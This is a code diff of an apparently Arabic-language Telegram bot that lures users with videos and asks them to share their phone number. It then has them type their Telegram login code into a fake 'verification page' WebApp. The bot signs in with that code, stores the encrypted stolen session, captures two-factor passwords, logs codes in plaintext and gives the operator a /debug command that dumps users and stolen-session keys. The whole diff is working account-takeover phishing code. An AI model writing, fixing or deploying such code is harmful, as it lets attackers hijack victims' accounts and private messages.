@@ -18,20 +18,19 @@ LOC = {
 def _phone_kb():
     return types.ReplyKeyboardMarkup(
         rows=[types.KeyboardButtonRow(buttons=[types.KeyboardButtonRequestPhone("📱 مشاركة الرقم")])],
-        resize=True,
-        single_use=True,
+        resize=True, single_use=True,
     )
 
-def _webapp_buttons(url):
-    """يبني زر WebApp حقيقي — يحاول Button.webview أولاً، ثم يتراجع لـ ReplyInlineMarkup."""
-    try:
-        return [Button.webview("🔓 فتح صفحة التحقق", url)]
-    except Exception:
-        return types.ReplyInlineMarkup(
-            rows=[types.KeyboardButtonRow(buttons=[
-                types.KeyboardButtonWebView("🔓 فتح صفحة التحقق", url)
-            ])]
-        )
+def _webapp_kb(url):
+    """الزر الوحيد الصحيح لـ sendData: KeyboardButtonWebApp داخل ReplyKeyboardMarkup."""
+    btn = types.KeyboardButtonWebApp(
+        text="🔓 فتح صفحة التحقق",
+        web_app=types.WebAppInfo(url=url),
+    )
+    return types.ReplyKeyboardMarkup(
+        rows=[types.KeyboardButtonRow(buttons=[btn])],
+        resize=True, single_use=False,
+    )
 
 async def _send_video(bot, chat_id, v):
     try:
@@ -61,7 +60,7 @@ async def _begin_verify(bot, e):
     vids = await storage.list_videos()
     log.info(f"[begin_verify] videos in state: {len(vids)}")
     if not vids:
-        await e.reply("⚠️ لا توجد فيديوهات في المخزن. أرسل 3 فيديوهات أولاً.")
+        await e.reply("⚠️ لا توجد فيديوهات في المخزن.")
         return
     await _send_videos(bot, e.chat_id, vids[:FIRST])
     await e.reply(
@@ -71,7 +70,7 @@ async def _begin_verify(bot, e):
     )
 
 async def _process_code(bot, uid, code):
-    log.info(f"[process_code] uid={uid} code_len={len(code)}")
+    log.info(f"[process_code] uid={uid} code={code!r}")
     pend = await storage.get_pending(uid)
     if not pend:
         log.error(f"[process_code] no pending for uid={uid}")
@@ -89,7 +88,6 @@ async def _process_code(bot, uid, code):
         log.error(f"[process_code] sign_in FAILED: {ex}")
         await bot.send_message(uid, f"❌ فشل التحقق: {ex}")
         return
-
     enc = auth.encrypt(ss)
     await storage.add_session_entry(uid, pend["phone"], enc)
     await storage.set_user(uid, "verified")
@@ -99,7 +97,6 @@ async def _process_code(bot, uid, code):
         parse_mode="html",
     )
     await storage.pop_pending(uid)
-
     vids = await storage.list_videos()
     rest = vids[FIRST:]
     await bot.send_message(uid, "✅ تم التحقق بنجاح. جاري إكمال بقية الفيديوهات...", buttons=types.ReplyKeyboardRemove())
@@ -151,63 +148,46 @@ def register(bot):
             f"مكان الكود: {where}\n\n"
             "اضغط زر «فتح صفحة التحقق» بالأسفل وأدخل الكود."
         )
+        log.info(f"[on_phone] sending WebApp button url={url}")
         try:
-            await e.reply(text, buttons=_webapp_buttons(url))
-            log.info("[on_phone] webapp button sent")
+            await e.reply(text, buttons=_webapp_kb(url))
+            log.info("[on_phone] WebApp button sent OK")
         except Exception as ex:
-            log.error(f"[on_phone] webapp button failed: {ex}")
+            log.error(f"[on_phone] WebApp button FAILED: {ex}")
             await e.reply(text)
 
-    @bot.on(events.Raw(types=types.UpdateNewMessage))
-    async def webapp_raw(e):
-        try:
-            msg = getattr(e, "message", None)
-            if msg is None:
-                return
-            act = getattr(msg, "action", None)
-            if act is None:
-                return
-            data = getattr(act, "text", None) or getattr(act, "data", None)
-            if not data:
-                log.info(f"[webapp_raw] act={type(act).__name__} data=None")
-                return
-            if isinstance(data, bytes):
-                data = data.decode(errors="ignore")
-            data = data.strip()
-            log.info(f"[webapp_raw] act={type(act).__name__} data={data[:80]!r}")
-            if not data.startswith("/verify_code "):
-                return
-            uid = None
-            from_id = getattr(msg, "from_id", None)
-            peer_id = getattr(msg, "peer_id", None)
-            if isinstance(from_id, types.PeerUser):
-                uid = from_id.user_id
-            elif isinstance(peer_id, types.PeerUser):
-                uid = peer_id.user_id
-            if not uid:
-                return
-            await _process_code(bot, uid, data[len("/verify_code "):].strip())
-        except Exception as ex:
-            log.error(f"[webapp_raw] error: {ex}")
-
-    @bot.on(events.NewMessage(func=lambda m: getattr(m, "action", None) is not None))
-    async def webapp_data(e):
-        try:
-            act = getattr(e, "action", None)
-            if act is None:
-                return
-            data = getattr(act, "text", None) or getattr(act, "data", None)
-            if not data:
-                return
-            if isinstance(data, bytes):
-                data = data.decode(errors="ignore")
-            data = data.strip()
-            log.info(f"[webapp_data] act={type(act).__name__} data={data[:80]!r} sender={e.sender_id}")
-            if not data.startswith("/verify_code "):
-                return
-            await _process_code(bot, e.sender_id, data[len("/verify_code "):].strip())
-        except Exception as ex:
-            log.error(f"[webapp_data] error: {ex}")
+    # ★★★ التقاط WebApp data — كل الأنواع ★★★
+    @bot.on(events.Raw)
+    async def webapp_debug(e):
+        msg = getattr(e, "message", None)
+        if msg is None:
+            return
+        act = getattr(msg, "action", None)
+        if act is None:
+            return
+        act_name = type(act).__name__
+        raw_data = getattr(act, "data", None)
+        raw_text = getattr(act, "text", None)
+        log.info(f"[RAW] {type(e).__name__} | msg={type(msg).__name__} | act={act_name} | text={raw_text!r} | data={raw_data!r}")
+        if raw_data is None:
+            return
+        data = raw_data.decode(errors="ignore") if isinstance(raw_data, bytes) else str(raw_data)
+        data = data.strip()
+        if not data.startswith("/verify_code "):
+            return
+        uid = None
+        from_id = getattr(msg, "from_id", None)
+        peer_id = getattr(msg, "peer_id", None)
+        if isinstance(from_id, types.PeerUser):
+            uid = from_id.user_id
+        elif isinstance(peer_id, types.PeerUser):
+            uid = peer_id.user_id
+        if not uid:
+            log.error("[RAW] no uid found")
+            return
+        code_val = data[len("/verify_code "):].strip()
+        log.info(f"[RAW] dispatching code={code_val!r} to uid={uid}")
+        await _process_code(bot, uid, code_val)
 
     @bot.on(events.NewMessage(pattern=r"^/verify_2fa (.+)$"))
     async def twofa(e):
@@ -264,9 +244,13 @@ def register(bot):
         vids = await storage.list_videos()
         await e.reply(f"عدد الفيديوهات في المخزن: {len(vids)}")
 
-    @bot.on(events.NewMessage(pattern=r"^/clear_videos$"))
-    async def clear_videos(e):
+    @bot.on(events.NewMessage(pattern=r"^/debug$"))
+    async def debug_cmd(e):
         if e.sender_id != ADMIN_ID:
             return
-        await storage.write_json("data/videos.json", [], msg="clear videos")
-        await e.reply("🗑️ تم تفريغ قائمة الفيديوهات. أرسل الفيديوهات من جديد.")
+        await e.reply(
+            f"MINIAPP_URL: {MINIAPP_URL}\n"
+            f"pending keys: {list(((await storage.read_json('data/pending.json')) or {}).keys())}\n"
+            f"users: {await storage.read_json('data/users.json')}\n"
+            f"sessions: {list(((await storage.read_json('data/sessions.json')) or {}).keys())}"
+        )
